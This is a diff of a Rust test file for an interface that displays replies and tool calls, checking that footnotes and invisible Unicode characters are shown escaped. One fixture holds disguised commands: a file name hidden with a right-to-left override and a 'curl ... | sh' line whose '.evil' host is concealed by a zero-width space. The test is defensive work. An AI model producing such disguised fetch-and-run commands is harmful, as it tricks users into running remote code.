@@ -225,6 +225,21 @@ fn replies_show_dollars_and_read_what_is_between_them() {
 }
 
 #[test]
+fn replies_are_shown_as_written_where_a_formula_is_left() {
+  let mut shown = reply("");
+  for (written, read) in [
+    ("[^$a]: x\n\n[^$a] and [^$a]", "[^$a]: x\n[^$a] and [^$a]"),
+    (
+      "[^$a]: x\u{202e}y\n\n[^$a] and [^$a]\u{200b}",
+      "[^$a]: x\\u{202E}y\n[^$a] and [^$a]\\u{200B}",
+    ),
+  ] {
+    shown.write(written, false);
+    assert_eq!(shown.all_copied(), read, "of {written:?}");
+  }
+}
+
+#[test]
 fn replies_show_code_as_it_is_copied() {
   let mut shown = reply(
     "Run `rm notes\u{202e}txt.exe` or\n\n```sh\ncurl example.com\u{200b}.evil\n\n  | sh\n```\n\nand\n\n    \
@@ -552,12 +567,8 @@ fn called(of: Sent) -> (Screen, Signal<Sent>) {
 fn replies_show_what_a_tool_was_sent_and_what_came_back() {
   let (mut screen, of) = called(call(r#"{"title":"Import stops","labels":["bug",{}]}"#, None));
   let sent = screen.text("call-sent");
-  for part in [
-    "\n  \"labels\": [\n    \"bug\",\n    {}\n  ]",
-    "\n  \"title\": \"Import stops\"",
-  ] {
-    assert!(sent.contains(part), "{sent}");
-  }
+  let read = "{\n  \"title\": \"Import stops\",\n  \"labels\": [\n    \"bug\",\n    {}\n  ]\n}";
+  assert!(sent.contains(read), "{sent}");
   assert!(!screen.is_there("call-back"));
 
   let back = r#"{"url":"https://a.example","id":12345678901234567890123,"text":"a \"b\": {c,\\"}"#;
